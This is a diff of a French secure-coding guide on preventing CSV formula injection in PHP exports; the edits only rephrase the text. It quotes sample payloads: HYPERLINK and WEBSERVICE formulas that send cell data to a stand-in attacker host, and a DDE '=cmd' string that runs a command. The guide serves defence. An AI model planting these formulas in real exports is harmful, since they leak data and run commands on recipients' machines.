@@ -1,6 +1,6 @@
 # How-to : Prévenir l'injection de formule CSV / tableur à l'export
 
-Quand votre API exporte des données fournies par l'utilisateur en CSV, le danger n'est pas sur votre serveur — il est sur le **tableur du destinataire**. Excel, Google Sheets et LibreOffice traitent une cellule dont le texte commence par `=`, `+`, `-`, `@`, une tabulation (`\t`) ou un retour chariot (`\r`) comme une **formule**. Un attaquant qui parvient à introduire dans votre base de données une chaîne comme `=cmd|'/c calc'!A0` ou `=HYPERLINK("https://evil.example/?"&A1)` la fera exécuter (DDE) ou exfiltrer la ligne quand un administrateur ouvrira le fichier exporté.
+Quand votre API exporte des données fournies par l'utilisateur en CSV, le danger n'est pas sur votre serveur — il est sur le **tableur du destinataire**. Excel, Google Sheets et LibreOffice traitent une cellule dont le texte commence par `=`, `+`, `-`, `@`, une tabulation (`\t`) ou un retour chariot (`\r`) comme une **formule**. Un attaquant qui parvient à introduire dans votre base de données une chaîne comme `=cmd|'/c calc'!A0` ou `=HYPERLINK("https://evil.example/?"&A1)` la verra s'exécuter (DDE) ou exfiltrer la ligne quand un administrateur ouvrira le fichier exporté.
 
 C'est l'**injection CSV** (alias injection de formule). C'est un problème d'*encodage de sortie* à la frontière d'export — distinct de l'[injection SQL](sql-injection.md) (un problème de requête) et de l'[import CSV en masse](csv-bulk-import.md) (un problème d'entrée).
 
@@ -16,7 +16,7 @@ Stockez ceci comme un « nom d'affichage » parfaitement valide, puis exportez l
 =HYPERLINK("https://evil.example/leak?d="&A1&A2, "Click for refund")
 ```
 
-- `=...HYPERLINK...` — exfiltre les cellules voisines vers une URL attaquante au clic.
+- `=...HYPERLINK...` — exfiltre les cellules voisines vers une URL contrôlée par l'attaquant au clic.
 - `=WEBSERVICE("https://evil.example/?"&A1)` — exfiltre **sans aucun clic** dans les anciens Excel.
 - `=cmd|'/c calc'!A0` — DDE ; peut exécuter une commande locale après une boîte de dialogue de confirmation.
 
@@ -49,7 +49,7 @@ function neutralizeCsvCell(string $value): string
 }
 ```
 
-La garde `!is_numeric()` est la partie que la plupart des implémentations ratent : préfixer aveuglément chaque `-`/`+` transforme le nombre légitime `-50` en texte `'-50`, cassant les sommes dans la feuille du destinataire. Les nombres passent ; seules les chaînes en forme de formule sont mises entre apostrophes.
+La garde `!is_numeric()` est la partie que la plupart des implémentations ratent : préfixer aveuglément chaque `-`/`+` transforme le nombre légitime `-50` en texte `'-50`, cassant les sommes dans la feuille du destinataire. Les nombres passent ; seules les chaînes en forme de formule sont préfixées d'une apostrophe.
 
 ---
 
@@ -78,7 +78,7 @@ a,b                        → "a,b"
 he said "hi"               → "he said ""hi"""
 ```
 
-> `escape=""` importe : le caractère d'échappement historique par défaut de PHP (`\`) produit une sortie qui **n'est pas** RFC 4180 et qu'Excel analyse mal. Passez toujours `""`.
+> `escape=""` est important : le caractère d'échappement historique par défaut de PHP (`\`) produit une sortie qui **n'est pas** RFC 4180 et qu'Excel analyse mal. Passez toujours `""`.
 
 ---
 
@@ -99,7 +99,7 @@ return $responseFactory->createResponse(200)
 
 - **`Content-Disposition: attachment`** force un téléchargement au lieu de laisser le navigateur rendre les octets (défense contre le content sniffing).
 - **assainissement du `filename`** — n'interpolez jamais un nom contrôlé par l'utilisateur sans supprimer `\r`, `\n` et `"` ; sinon il devient un vecteur d'injection d'en-tête.
-- **BOM (`\u{FEFF}`)** — optionnel ; fait ouvrir correctement l'UTF-8 par Excel. Cela n'affecte pas la défense contre l'injection.
+- **BOM (`\u{FEFF}`)** — optionnel ; permet à Excel d'ouvrir correctement l'UTF-8. Cela n'affecte pas la défense contre l'injection.
 
 Gardez la neutralisation dans la couche d'export (un petit value object `CsvWriter`), et non dispersée dans les handlers — la même garantie couvre alors chaque endpoint d'export.
 
@@ -117,7 +117,7 @@ Gardez la neutralisation dans la couche d'export (un petit value object `CsvWrit
 ### V-02 — Exécution de commande DDE (`=cmd|...`) ✅ SAFE
 
 **Risque** : `=cmd|'/c calc'!A0` déclenche le DDE et peut exécuter une commande locale.
-**Constat** : SAFE — le payload commence par `=` et n'est pas numérique, il est donc mis entre apostrophes (`"'=cmd|'/c calc'!A0"`).
+**Constat** : SAFE — le payload commence par `=` et n'est pas numérique, il est donc préfixé d'une apostrophe (`"'=cmd|'/c calc'!A0"`).
 
 ---
 
@@ -138,7 +138,7 @@ Gardez la neutralisation dans la couche d'export (un petit value object `CsvWrit
 ### V-05 — Contournement par préfixe tabulation / retour chariot ✅ SAFE
 
 **Risque** : Un `\t` ou `\r` initial est supprimé par certains parseurs, exposant un `=` en dessous (`\t=1+1`).
-**Constat** : SAFE — `\t` et `\r` sont eux-mêmes dans l'ensemble `$dangerous`, donc toute la cellule est mise entre apostrophes avant tout retrait.
+**Constat** : SAFE — `\t` et `\r` sont eux-mêmes dans l'ensemble `$dangerous`, donc toute la cellule est préfixée d'une apostrophe avant tout retrait.
 
 ---
 
